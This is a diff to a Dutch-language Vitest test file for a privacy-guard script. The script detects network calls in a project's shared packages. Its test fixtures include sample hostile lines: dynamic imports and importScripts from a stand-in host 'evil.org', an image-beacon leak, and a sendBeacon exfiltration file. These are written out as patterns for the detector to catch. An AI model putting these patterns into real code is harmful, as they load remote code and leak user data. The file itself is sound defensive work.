@@ -6,14 +6,19 @@ import { afterEach, describe, expect, it } from 'vitest'
 import {
   ConfigFout,
   formatteer,
+  NETWERK_UITZONDERINGEN,
   isBronPad,
+  isNetwerkPad,
   isToegestaan,
   laadAllowlist,
   run,
   scanBestanden,
   scanBronnen,
+  scanNetwerkBronnen,
+  scanNetwerkcode,
   valideerAllowlist,
   vindHosts,
+  vindNetwerkcode,
 } from './privacy-guard.mjs'
 
 // Bewaakt ADR-0001 en architectuur §8.6 (#6): elk extern domein buiten de allowlist doet de
@@ -401,5 +406,146 @@ describe('integratie: de echte repo', () => {
     expect(bestanden.some((p) => p.startsWith('apps/shell/e2e/'))).toBe(false)
     expect(bestanden.some((p) => /\.test\./.test(p))).toBe(false)
     expect(overtredingen).toEqual([])
+  })
+})
+
+describe('netwerkcode in de gedeelde packages (#172, ADR-0001)', () => {
+  const wat = (tekst, pad) => vindNetwerkcode(tekst, pad).map((t) => t.wat)
+
+  it.each([
+    ['fetch', "export const f = () => fetch('/api')", 'fetch'],
+    ['window.fetch', 'export const f = () => window.fetch(x)', 'fetch'],
+    ['globalThis[\'fetch\']', "export const f = () => globalThis['fetch'](x)", 'fetch'],
+    ['XMLHttpRequest', 'const x = new XMLHttpRequest()', 'XMLHttpRequest'],
+    ['WebSocket', 'const w = new WebSocket(u)', 'WebSocket'],
+    ['EventSource', 'const e = new EventSource(u)', 'EventSource'],
+    ['sendBeacon', 'navigator.sendBeacon(u, b)', 'sendBeacon'],
+    ['import() van een URL', "await import('https://evil.org/x.js')", 'import() van een URL'],
+    ['import() protocol-relatief', "await import('//evil.org/x.js')", 'import() van een URL'],
+    ['import() met een data-URL', "await import('data:text/javascript,1')", 'import() van een URL'],
+    ['import() met een variabele', 'await import(pad)', 'import() zonder vaste module'],
+    ['import() met een template', 'await import(`./${pad}`)', 'import() zonder vaste module'],
+  ])('vindt %s', (_naam, tekst, verwacht) => {
+    expect(wat(tekst, 'packages/core/src/a.ts')).toContain(verwacht)
+  })
+
+  it('vindt het ook in TSX, met het juiste regelnummer', () => {
+    const treffers = vindNetwerkcode('export function A() {\n  return <button onClick={() => fetch(u)} />\n}\n', 'packages/ui/src/A.tsx')
+    expect(treffers).toEqual([{ regel: 2, wat: 'fetch' }])
+  })
+
+  it.each([
+    ['commentaar', "// niet via fetch('/config.json')\n/* XMLHttpRequest, WebSocket */\nexport const a = 1"],
+    ['een string', "export const tekst = 'geen fetch of sendBeacon hier'"],
+    ['een gewone import()', "export const m = () => import('./lokaal')"],
+    ['een gelijkende naam', 'export const prefetch = 1; const fetched = 2; export { fetched }'],
+  ])('geen vals alarm bij %s', (_naam, tekst) => {
+    expect(vindNetwerkcode(tekst, 'packages/core/src/a.ts')).toEqual([])
+  })
+
+  it('scanNetwerkcode geeft pad, regel en wat, nooit de regel zelf', () => {
+    expect(scanNetwerkcode([{ pad: 'packages/core/src/a.ts', inhoud: "const geheim = 'x'\nfetch(geheim)" }])).toEqual([
+      { pad: 'packages/core/src/a.ts', regel: 2, wat: 'fetch' },
+    ])
+  })
+
+  it('isNetwerkPad: de packages core, connectors, ui en export, zonder tests, testkit en contractsuite', () => {
+    expect(isNetwerkPad('packages/core/src/recent.ts')).toBe(true)
+    expect(isNetwerkPad('packages/connectors/src/encrypted.ts')).toBe(true)
+    expect(isNetwerkPad('packages/ui/src/UnlockScreenView.tsx')).toBe(true)
+    expect(isNetwerkPad('packages/export/src/index.ts')).toBe(true)
+    expect(isNetwerkPad('packages/core/src/recent.test.ts')).toBe(false)
+    expect(isNetwerkPad('packages/core/src/testkit.ts')).toBe(false)
+    expect(isNetwerkPad('packages/connectors/src/contract.ts')).toBe(false)
+    expect(isNetwerkPad('packages/ui/src/styles.css')).toBe(false)
+    // De licentie haalt bewust een token op (ADR-0005); die valt hier niet onder.
+    expect(isNetwerkPad('packages/license/src/fetch.ts')).toBe(false)
+    expect(isNetwerkPad('apps/gezinsplan/src/App.tsx')).toBe(false)
+  })
+
+  // Aangepast na de review van #172: de brede regex voor elk bestand met de naam testkit.ts of
+  // contract.ts is vervangen door deze twee exacte paden, elk met een reden. Netwerkcode in
+  // productiecode krijgt nog altijd geen uitzondering.
+  it('alleen de testkit en de contractsuite zijn uitgezonderd, op hun exacte pad en met een reden', () => {
+    expect([...NETWERK_UITZONDERINGEN.keys()].sort()).toEqual(['packages/connectors/src/contract.ts', 'packages/core/src/testkit.ts'])
+    for (const reden of NETWERK_UITZONDERINGEN.values()) expect(reden).toMatch(/\S{10,}/)
+  })
+
+  it('een bestand met dezelfde naam op een ander pad valt wel onder de check', () => {
+    expect(isNetwerkPad('packages/ui/src/sessie/contract.ts')).toBe(true)
+    expect(isNetwerkPad('packages/connectors/src/m365/testkit.ts')).toBe(true)
+    expect(isNetwerkPad('packages/core/src/contract.ts')).toBe(true)
+    expect(isNetwerkPad('packages/connectors/src/testkit.ts')).toBe(true)
+  })
+
+  it.each([
+    ['new Image()', "const i = new Image(); i.src = u + '?d=' + titel", 'new Image()'],
+    ['new window.Image()', 'const i = new window.Image()', 'new Image()'],
+    ['WebTransport', 'const w = new WebTransport(u)', 'WebTransport'],
+    ['RTCPeerConnection', 'const p = new RTCPeerConnection(c)', 'RTCPeerConnection'],
+    ['Worker', "const w = new Worker('/w.js')", 'Worker'],
+    ['SharedWorker', "const w = new SharedWorker('/w.js')", 'SharedWorker'],
+    ['importScripts', "importScripts('https://evil.org/x.js')", 'importScripts'],
+    ['serviceWorker.register', "navigator.serviceWorker.register('/sw.js')", 'serviceWorker'],
+    ['fetchLater', 'fetchLater(u, { method: "POST", body: b })', 'fetchLater'],
+    ['window.open', 'window.open(u)', 'window.open'],
+    ['globalThis.open', 'globalThis.open(u)', 'window.open'],
+    ['Reflect.get met fetch', "Reflect.get(globalThis, 'fetch')(u)", 'fetch'],
+    ['Reflect.get met sendBeacon', 'Reflect.get(navigator, `sendBeacon`)', 'sendBeacon'],
+    ["globalThis['WebSocket']", "new globalThis['WebSocket'](u)", 'WebSocket'],
+  ])('vindt ook %s', (_naam, tekst, verwacht) => {
+    expect(wat(tekst, 'packages/core/src/a.ts')).toContain(verwacht)
+  })
+
+  it.each([
+    ['img src', 'export const A = ({ u }) => <img src={u} />', 'dynamische src'],
+    ['a href', 'export const A = ({ u }) => <a href={u}>x</a>', 'dynamische href'],
+    ['form action', 'export const A = ({ u }) => <form action={u} />', 'dynamische action'],
+    ['button formAction', 'export const A = ({ u }) => <button formAction={u} />', 'dynamische formAction'],
+    ['img srcSet', 'export const A = ({ u }) => <img srcSet={`${u} 2x`} />', 'dynamische srcSet'],
+  ])('vindt een dynamische URL in JSX: %s', (_naam, tekst, verwacht) => {
+    expect(wat(tekst, 'packages/ui/src/A.tsx')).toContain(verwacht)
+  })
+
+  it.each([
+    ['een vaste href', 'export const A = () => <a href="#inhoud">x</a>'],
+    ['een vaste href als expressie', "export const A = () => <a href={'#inhoud'}>x</a>"],
+    ['een eigen component met een href-prop', 'export const A = ({ u }) => <Link href={u} />'],
+    ['dialog.open', 'export const f = (d: HTMLDialogElement) => d.open'],
+    ['een eigen open()', 'export const f = (store) => store.open(ref)'],
+    ['IndexedDB open', 'export const f = (factory) => factory.open(naam, 1)'],
+    ['een type Image', 'export type Image = { breedte: number }'],
+    ['Reflect.get met een gewone naam', "export const f = (o) => Reflect.get(o, 'naam')"],
+  ])('geen vals alarm bij %s', (_naam, tekst) => {
+    expect(vindNetwerkcode(tekst, 'packages/ui/src/a.tsx')).toEqual([])
+  })
+
+  it('een overtreding in een package wordt gevonden', () => {
+    const root = mkdtempSync(join(tmpdir(), 'guard-netwerk-'))
+    try {
+      mkdirSync(join(root, 'packages/connectors/src'), { recursive: true })
+      writeFileSync(join(root, 'packages/connectors/src/lek.ts'), 'export const lek = (t: string) => navigator.sendBeacon("/x", t)\n')
+      writeFileSync(join(root, 'packages/connectors/src/lek.test.ts'), 'fetch("/mag-in-een-test")\n')
+      const { bestanden, overtredingen } = scanNetwerkBronnen(root, ['packages/connectors/src/lek.ts', 'packages/connectors/src/lek.test.ts'])
+      expect(bestanden).toEqual(['packages/connectors/src/lek.ts'])
+      expect(overtredingen).toEqual([{ pad: 'packages/connectors/src/lek.ts', regel: 1, wat: 'sendBeacon' }])
+    } finally {
+      rmSync(root, { recursive: true, force: true })
+    }
+  })
+
+  it('de echte repo: de packages zijn gescand en bevatten geen netwerkcode', () => {
+    const { bestanden, overtredingen } = scanNetwerkBronnen()
+    expect(bestanden).toContain('packages/core/src/devicePolicy.ts')
+    expect(bestanden).toContain('packages/connectors/src/encrypted.ts')
+    expect(bestanden).toContain('packages/ui/src/index.ts')
+    expect(bestanden.some((p) => /\.test\./.test(p))).toBe(false)
+    expect(overtredingen).toEqual([])
+  })
+
+  it('run in de bronmodus meldt de netwerkcheck', () => {
+    const uit = []
+    expect(run({ log: (s) => uit.push(s), fout: () => {} })).toBe(0)
+    expect(uit.join('\n')).toMatch(/geen netwerkcode/)
   })
 })
